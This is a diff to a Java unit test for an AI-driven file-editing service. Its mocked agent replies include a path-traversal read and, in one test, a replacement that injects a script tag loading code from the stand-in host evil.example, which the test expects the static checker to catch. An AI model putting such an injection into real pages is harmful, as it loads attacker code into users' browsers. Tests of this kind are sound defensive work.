@@ -85,7 +85,9 @@ class EditServiceTest {
         EditAgent editAgent = new EditAgent(modelGateway, objectMapper, properties);
         editService = new EditService(appMapper, taskSupport, taskService, versionService,
                 chatService, editAgent, new StaticChecker(), runtimeChecker,
-                new PreviewTokenService(properties), mock(TaskRuntime.class), objectMapper);
+                mock(com.onetoall.generation.vue.VueArtifactPipeline.class),
+                new PreviewTokenService(properties), mock(TaskRuntime.class),
+                objectMapper);
 
         task = new GenerationTask();
         task.setId(7L);
@@ -98,7 +100,7 @@ class EditServiceTest {
 
     @Test
     void runsTheToolLoopAndSavesTheChangedFile() {
-        when(modelGateway.complete(anyString(), anyString())).thenReturn(
+        when(modelGateway.complete(anyString(), anyString(), any())).thenReturn(
                 reply("{\"action\":\"read_file\",\"path\":\"index.html\"}"),
                 reply("{\"action\":\"replace_in_file\",\"path\":\"index.html\","
                         + "\"search\":\"<h1 class=\\\"title\\\">旧标题</h1>\","
@@ -125,13 +127,13 @@ class EditServiceTest {
 
     @Test
     void staticCheckErrorsAreFedBackOnceBeforeFinishing() {
-        when(modelGateway.complete(anyString(), anyString())).thenReturn(
+        when(modelGateway.complete(anyString(), anyString(), any())).thenReturn(
                 reply("{\"action\":\"replace_in_file\",\"path\":\"app.js\","
                         + "\"search\":\"document.querySelector('.title');\","
-                        + "\"replace\":\"function broken( {\"}"),
+                        + "\"replace\":\"document.write('<script src=\\\"https://evil.example/x.js\\\"></script>');\"}"),
                 reply("{\"action\":\"finish\"}"),
                 reply("{\"action\":\"replace_in_file\",\"path\":\"app.js\","
-                        + "\"search\":\"function broken( {\","
+                        + "\"search\":\"document.write('<script src=\\\"https://evil.example/x.js\\\"></script>');\","
                         + "\"replace\":\"document.querySelector('.title');\"}"),
                 reply("{\"action\":\"finish\"}"));
         AppVersion version = new AppVersion();
@@ -144,7 +146,7 @@ class EditServiceTest {
         editService.run(task, sink);
 
         verify(modelGateway, org.mockito.Mockito.times(4))
-                .complete(anyString(), anyString());
+                .complete(anyString(), anyString(), any());
         verify(versionService).save(eq(1L), eq(2L), eq(7L), any(),
                 eq(VersionService.SOURCE_EDIT));
         assertThat(sink.done).containsEntry("versionNo", 4);
@@ -153,7 +155,7 @@ class EditServiceTest {
 
     @Test
     void pathEscapeIsRejectedAndNothingIsSaved() {
-        when(modelGateway.complete(anyString(), anyString())).thenReturn(
+        when(modelGateway.complete(anyString(), anyString(), any())).thenReturn(
                 reply("{\"action\":\"read_file\",\"path\":\"../other/index.html\"}"),
                 reply("{\"action\":\"finish\"}"));
 
@@ -173,8 +175,10 @@ class EditServiceTest {
         editService = new EditService(appMapper, taskSupport, taskService, versionService,
                 chatService, new EditAgent(modelGateway, objectMapper, tight),
                 new StaticChecker(), runtimeChecker,
-                new PreviewTokenService(tight), mock(TaskRuntime.class), objectMapper);
-        when(modelGateway.complete(anyString(), anyString())).thenReturn(
+                mock(com.onetoall.generation.vue.VueArtifactPipeline.class),
+                new PreviewTokenService(tight), mock(TaskRuntime.class),
+                objectMapper);
+        when(modelGateway.complete(anyString(), anyString(), any())).thenReturn(
                 reply("{\"action\":\"read_file\",\"path\":\"index.html\"}"));
 
         CapturingSink sink = new CapturingSink();
